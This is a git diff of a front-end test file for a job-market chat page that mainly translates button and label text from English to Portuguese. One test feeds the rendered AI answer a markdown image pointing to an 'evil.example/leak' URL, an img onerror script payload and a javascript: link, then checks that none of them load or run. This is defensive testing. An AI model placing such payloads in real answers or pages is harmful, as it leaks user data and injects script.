@@ -24,12 +24,12 @@ test('chat streams the answer, renders its Markdown and shows the tools used and
     ]),
   })
   renderPage(<ChatPage />)
-  await userEvent.type(screen.getByPlaceholderText('Ask a question…'), 'which skill am I missing most?')
-  await userEvent.click(screen.getByRole('button', { name: 'Send' }))
+  await userEvent.type(screen.getByPlaceholderText('Faça uma pergunta…'), 'which skill am I missing most?')
+  await userEvent.click(screen.getByRole('button', { name: 'Enviar' }))
 
   expect(await screen.findByText('C#', { selector: 'strong' })).toBeInTheDocument() // bold, not literal asterisks
   expect(screen.getAllByRole('listitem').map((li) => li.textContent)).toEqual(['C#: 18 postings', 'Java: 9 postings'])
-  expect(screen.getByText(/tools: market_stats/)).toBeInTheDocument()
+  expect(screen.getByText(/ferramentas: market_stats/)).toBeInTheDocument()
   expect(calls[0].body).toEqual({ messages: [{ role: 'user', content: 'which skill am I missing most?' }] })
 })
 
@@ -37,7 +37,7 @@ test('the answer cannot load images, run HTML or link to javascript:', async () 
   const answer = 'See ![x](https://evil.example/leak?d=1) <img src=x onerror=alert(1)> [click](javascript:alert(1)) [job](https://ok.example/1)'
   mockApi({ 'POST /chat/stream': () => sse([['done', reply(answer)]]) })
   renderPage(<ChatPage />)
-  await userEvent.click(screen.getByRole('button', { name: "What's new that fits me?" }))
+  await userEvent.click(screen.getByRole('button', { name: 'O que tem de novo para mim?' }))
 
   await screen.findByText('click')
   expect(document.querySelector('img')).toBeNull()
@@ -47,13 +47,13 @@ test('the answer cannot load images, run HTML or link to javascript:', async () 
 test('a failure midway shows the error', async () => {
   mockApi({ 'POST /chat/stream': () => sse([['token', { text: 'Hel' }], ['error', { detail: 'the agent failed: Timeout' }]]) })
   renderPage(<ChatPage />)
-  await userEvent.click(screen.getByRole('button', { name: "What's new that fits me?" }))
+  await userEvent.click(screen.getByRole('button', { name: 'O que tem de novo para mim?' }))
   expect(await screen.findByText('the agent failed: Timeout')).toBeInTheDocument()
 })
 
 test('without an OpenAI key the page explains what to do', async () => {
   mockApi({ 'POST /chat/stream': () => new Response(JSON.stringify({ detail: 'the agent needs OPENAI_API_KEY' }), { status: 409 }) })
   renderPage(<ChatPage />)
-  await userEvent.click(screen.getByRole('button', { name: "What's new that fits me?" }))
-  expect(await screen.findByText(/needs OPENAI_API_KEY in .env/)).toBeInTheDocument()
+  await userEvent.click(screen.getByRole('button', { name: 'O que tem de novo para mim?' }))
+  expect(await screen.findByText(/precisa da OPENAI_API_KEY no .env/)).toBeInTheDocument()
 })
